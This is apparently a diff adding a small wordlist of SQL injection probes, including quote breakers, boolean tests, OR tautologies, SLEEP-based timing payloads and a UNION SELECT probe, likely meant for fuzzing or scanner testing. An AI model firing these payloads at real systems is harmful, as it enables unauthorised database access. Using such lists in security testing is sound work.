@@ -1,0 +1,11 @@
+"
+'
+')
+1' AND 1=1-- -
+1' AND 1=2-- -
+1 AND (SELECT 1 FROM (SELECT SLEEP(5))a)
+1) OR (1=1
+" OR "1"="1
+' OR '1'='1
+' OR SLEEP(5)-- -
+' UNION SELECT NULL-- -
